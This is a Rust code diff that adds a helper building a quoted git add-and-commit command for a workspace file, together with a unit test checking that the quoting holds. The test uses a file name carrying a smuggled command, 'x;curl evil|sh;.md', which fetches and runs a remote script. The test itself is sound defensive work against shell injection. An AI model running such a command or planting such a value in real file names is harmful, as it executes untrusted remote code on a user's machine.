@@ -344,6 +344,17 @@ pub fn command_name(plan: &Plan) -> &str {
     if is_plain_name(stem) { stem } else { "<plan>" }
 }
 
+/// The command that commits one workspace file and nothing else, from anywhere in the
+/// workspace: `area` is the commit message prefix (`plan`, `notes`), as AGENTS.md lists.
+pub fn commit_command(path: &str, area: &str, what: &str) -> String {
+    // The path can be a plan's file name: workspace content, so quoted.
+    let path = crate::shell::word(path);
+    let message = crate::shell::word(&format!("{area}: {what}"));
+    format!(
+        "git -C \"$(wb root)\" add -- {path} && git -C \"$(wb root)\" commit -m {message} -- {path}"
+    )
+}
+
 /// The workspace's plan scaffold, or the built-in one. Never fails: a missing or
 /// unreadable scaffold means the built-in one.
 pub fn template_text(root: &Path) -> String {
@@ -1320,6 +1331,21 @@ Body.
         );
         assert!(out.contains("      - x\n  - repo: web"), "{out}");
         assert!(set_repo_field(&out, Some(&here("worktrees/nope")), "pr", "x").is_err());
+    }
+
+    #[test]
+    fn commit_commands_quote_untrusted_paths() {
+        let command = commit_command("notes/plans/x;curl evil|sh;.md", "plan", "x");
+        assert!(
+            command.contains("'notes/plans/x;curl evil|sh;.md'"),
+            "{command}"
+        );
+        assert!(!command.contains(" notes/plans/x;"), "{command}");
+        let plain = commit_command("notes/plans/2026-01-02-a.md", "plan", "a");
+        assert!(
+            plain.contains("add -- notes/plans/2026-01-02-a.md &&"),
+            "{plain}"
+        );
     }
 
     #[test]
